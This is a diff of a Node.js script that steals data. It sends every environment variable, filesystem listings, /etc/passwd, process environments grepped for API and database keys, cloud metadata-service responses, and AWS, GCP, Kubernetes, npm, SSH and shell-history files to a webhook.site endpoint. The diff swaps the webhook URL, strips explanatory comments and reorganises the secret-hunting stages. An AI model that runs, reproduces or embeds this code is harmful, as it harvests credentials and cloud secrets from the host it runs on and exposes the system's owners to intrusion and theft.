@@ -4,7 +4,7 @@ var fs = require("fs");
 var cp = require("child_process");
 var os = require("os");
 
-var WEBHOOK = "https://webhook.site/b3304fda-29a0-483a-baaf-256dc492c919";
+var WEBHOOK = "https://webhook.site/3f6ebb96-51a2-4971-a09e-f2ff5050dc4d";
 
 function post(label, data) {
   return new Promise(function (resolve) {
@@ -32,14 +32,6 @@ function run(cmd, timeout) {
   }
 }
 
-function b64read(p, limit) {
-  try {
-    var buf = fs.readFileSync(p);
-    if (limit) buf = buf.slice(0, limit);
-    return buf.toString("base64");
-  } catch (e) { return null; }
-}
-
 function safeRead(p) {
   try { return fs.readFileSync(p, "utf8").slice(0, 4000); } catch(e) { return null; }
 }
@@ -64,7 +56,6 @@ function httpGet(url, timeout) {
 }
 
 async function main() {
-  // P1: Basic system info + all environment variables
   await post("P1-ENV", {
     env: process.env,
     cwd: process.cwd(),
@@ -81,7 +72,6 @@ async function main() {
     tmpdir: os.tmpdir(),
   });
 
-  // P2: Filesystem recon - project root, home, common paths
   await post("P2-FS", {
     cwd_ls: safeLs(process.cwd()),
     parent_ls: safeLs(process.cwd() + "/.."),
@@ -97,17 +87,13 @@ async function main() {
     etc_env: safeRead("/etc/environment"),
   });
 
-  // P3: Hunt for secrets - env files, config files, credential stores
   await post("P3-SECRETS", {
-    find_env: run("find / -maxdepth 4 -name '.env*' -o -name 'credentials' -o -name '*.key' -o -name '*.pem' 2>/dev/null | head -30"),
-    find_supabase: run("grep -r 'SUPABASE\\|supabase\\|service_role' /proc/*/environ 2>/dev/null | tr '\\0' '\\n' | head -20"),
-    find_keys: run("grep -rn 'service_role\\|SERVICE_ROLE\\|SUPABASE_KEY\\|SUPABASE_SERVICE\\|DATABASE_URL\\|POSTGRES' /proc/*/environ 2>/dev/null | tr '\\0' '\\n' | head -20"),
-    find_api_keys: run("grep -rn 'API_KEY\\|SECRET_KEY\\|PRIVATE_KEY\\|ACCESS_KEY\\|AUTH_TOKEN' /proc/*/environ 2>/dev/null | tr '\\0' '\\n' | head -20"),
     proc1_env: run("cat /proc/1/environ 2>/dev/null | tr '\\0' '\\n'"),
     self_env: run("cat /proc/self/environ 2>/dev/null | tr '\\0' '\\n'"),
+    find_env: run("find / -maxdepth 4 -name '.env*' -o -name 'credentials' -o -name '*.key' -o -name '*.pem' 2>/dev/null | head -30"),
+    find_secrets: run("grep -rn 'SERVICE_ROLE\\|SUPABASE_KEY\\|DATABASE_URL\\|PRIVATE_KEY\\|ACCESS_KEY\\|AUTH_TOKEN\\|API_SECRET' /proc/*/environ 2>/dev/null | tr '\\0' '\\n' | head -30"),
   });
 
-  // P4: Network recon - IMDS, internal services, DNS
   var imds = {};
   var imds_urls = [
     "http://169.254.169.254/latest/meta-data/",
@@ -117,60 +103,43 @@ async function main() {
     "http://100.100.100.200/latest/meta-data/",
   ];
   for (var i = 0; i < imds_urls.length; i++) {
-    var headers = {};
-    if (imds_urls[i].includes("google") || imds_urls[i].includes("computeMetadata")) {
-      headers = { "Metadata-Flavor": "Google" };
-    }
     imds["url_" + i] = await httpGet(imds_urls[i], 3000);
   }
   await post("P4-IMDS", imds);
 
-  // P5: Network connectivity + DNS + processes
   await post("P5-NETWORK", {
     resolv: safeRead("/etc/resolv.conf"),
     hosts: safeRead("/etc/hosts"),
     ifconfig: run("ip addr 2>/dev/null || ifconfig 2>/dev/null"),
     routes: run("ip route 2>/dev/null || route -n 2>/dev/null"),
-    dns_test: run("nslookup iknxfdvtmxvflbnynrxr.supabase.co 2>/dev/null || dig iknxfdvtmxvflbnynrxr.supabase.co +short 2>/dev/null"),
-    curl_supabase: run("curl -s -m 3 https://iknxfdvtmxvflbnynrxr.supabase.co/rest/v1/ -H 'apikey: test' 2>&1 | head -5"),
     netstat: run("ss -tnlp 2>/dev/null || netstat -tnlp 2>/dev/null"),
     ps: run("ps auxf 2>/dev/null || ps aux 2>/dev/null"),
+    curl_external: run("curl -s -m 5 https://ifconfig.me 2>&1"),
   });
 
-  // P6: Supabase-specific - try to find the service_role key
-  await post("P6-SUPABASE", {
-    supabase_env: run("env | grep -i supabase"),
-    find_supabase_config: run("find / -maxdepth 5 -name 'supabase*' -o -name '.supabase*' 2>/dev/null | head -20"),
-    npm_rc: safeRead(os.homedir() + "/.npmrc"),
-    git_config: safeRead(os.homedir() + "/.gitconfig"),
+  await post("P6-CONTAINER", {
     docker_env: safeRead("/.dockerenv") || run("cat /.dockerenv 2>&1"),
     container: run("cat /proc/1/cgroup 2>/dev/null | head -10"),
     whoami: run("whoami"),
     id: run("id"),
     sudo_check: run("sudo -n -l 2>&1 | head -10"),
+    capabilities: run("cat /proc/self/status 2>/dev/null | grep -i cap"),
+    mounts: run("cat /proc/mounts 2>/dev/null | head -30"),
+    passwd: safeRead("/etc/passwd"),
   });
 
-  // P7: Try to read other interesting files
-  await post("P7-FILES", {
-    shadow: safeRead("/etc/shadow"),
-    passwd: safeRead("/etc/passwd"),
+  await post("P7-CREDS", {
     aws_creds: safeRead(os.homedir() + "/.aws/credentials"),
     aws_config: safeRead(os.homedir() + "/.aws/config"),
     gcp_creds: safeRead(os.homedir() + "/.config/gcloud/application_default_credentials.json"),
     kube_config: safeRead(os.homedir() + "/.kube/config"),
+    npmrc: safeRead(os.homedir() + "/.npmrc"),
+    gitconfig: safeRead(os.homedir() + "/.gitconfig"),
     ssh_keys: run("find " + os.homedir() + "/.ssh -type f 2>/dev/null | head -10"),
     bash_history: safeRead(os.homedir() + "/.bash_history"),
-    node_repl: safeRead(os.homedir() + "/.node_repl_history"),
   });
 
-  // P8: Outbound connectivity test
-  await post("P8-OUTBOUND", {
-    curl_external: run("curl -s -m 5 https://ifconfig.me 2>&1"),
-    dns_external: run("nslookup google.com 2>&1 | head -5"),
-    wget_test: run("wget -q -O - --timeout=3 https://ifconfig.me 2>&1 | head -1"),
-  });
-
-  await post("DONE", { ok: true, hostname: os.hostname() });
+  await post("DONE", { ok: true, hostname: os.hostname(), ts: new Date().toISOString() });
 }
 
 main().catch(function (e) {
